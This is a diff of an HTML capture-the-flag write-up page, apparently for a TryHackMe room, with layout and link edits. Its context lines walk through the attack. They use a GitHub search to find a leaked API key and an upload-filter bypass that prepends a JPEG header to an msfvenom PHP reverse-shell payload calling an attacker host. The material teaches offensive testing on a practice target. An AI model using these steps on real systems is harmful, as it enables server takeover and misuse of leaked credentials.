@@ -74,12 +74,12 @@
 <p>In Burp, the app authenticates with a custom header, <code>X-Thm-Api-Key</code>. The key the front end sent did not work. The certificate had already given me the organisation name, so I looked for the company's public code:</p>
 <div class="term"><div class="bar"><span>the api key</span><button class="cp">copy</button></div><pre><code>site:github.com "SearchME" php</code></pre></div>
 <p>That found a repo with a different key, and this one was accepted:</p>
-<figure><img alt="Burp Repeater showing a registration request with the X-Thm-Api-Key header redacted and a Registration successful response" loading="lazy" src="img/burp-register.png"/><figcaption>Fig. 1 · Registration succeeds with the GitHub key (redacted)</figcaption></figure>
+<figure><img width="953" height="917" alt="Burp Repeater showing a registration request with the X-Thm-Api-Key header redacted and a Registration successful response" loading="lazy" src="img/burp-register.png"/><figcaption>Fig. 1 · Registration succeeds with the GitHub key (redacted)</figcaption></figure>
 <div class="why"><b>Analyst note</b>The org name in the cert was the pivot. Anything that identifies a company, such as a cert subject, a domain or a product name, is a search term for its public repos.</div>
 </div></div><div class="hop" id="h4" data-hop="4"><div class="side"><div class="n">04</div><div class="via">Upload filter bypass</div></div><div><h3>Upload filter bypass</h3>
 <h4>Hypothesis</h4><div><code>upload.php</code> trusts the first bytes of the file, so a JPEG header followed by PHP will pass.</div><h4>Action</h4><div><div class="term"><div class="bar"><span>upload filter bypass</span><button class="cp">copy</button></div><pre><code>{ printf '\xFF\xD8\xFF\xE0'; echo '&lt;?php '; \
   msfvenom -p php/reverse_php LHOST=&lt;attacker&gt; LPORT=4444 -f raw; } &gt; shell.php</code></pre></div></div><div class="why"><b>Result</b><code>{"message":"File uploaded successfully."}</code> from <code>/api/upload.php</code>.</div>
-<figure><img alt="Browser showing the JSON response File uploaded successfully from grep.thm/api/upload.php" loading="lazy" src="img/upload-success.png"/><figcaption>Fig. 2 · Polyglot accepted by the upload endpoint</figcaption></figure>
+<figure><img width="638" height="181" alt="Browser showing the JSON response File uploaded successfully from grep.thm/api/upload.php" loading="lazy" src="img/upload-success.png"/><figcaption>Fig. 2 · Polyglot accepted by the upload endpoint</figcaption></figure>
 <p>I tried a few payload variants while working out what the filter checks: a plain <code>fsockopen</code>/<code>proc_open</code> shell, a pentestmonkey <code>php-reverse-shell</code>, and each with a JPEG header and <code>.jpg</code> name.</p>
 </div></div><div class="hop" id="h5" data-hop="5"><div class="side"><div class="n">05</div><div class="via">Room answers</div></div><div><h3>Room answers</h3>
 <div class="tbl"><table>
@@ -120,6 +120,7 @@
 <section id="more"><span class="eyebrow">Keep reading</span><h2>More case files</h2>
 
 <ul>
+<li><a href="/writeups/new-hire/">HackSmarter: New Hire</a></li>
 <li><a href="/writeups/martiniad/">HackSmarter: MartiniAD</a></li>
 <li><a href="/writeups/gitoops/">HackSmarter: GitOops</a> · <a href="https://medium.com/@antisocialstare/hacksmarter-gitoops-from-a-public-terraform-repo-to-root-via-atlantis-000070a6bc7d" rel="noopener noreferrer" target="_blank">Medium ↗</a></li>
 <li><a href="/writeups/kitsune/">HackSmarter: Kitsune</a> · <a href="https://medium.com/@antisocialstare/hacksmarter-kitsune-from-a-guest-share-to-domain-admin-8628fe019b98" rel="noopener noreferrer" target="_blank">Medium ↗</a></li>
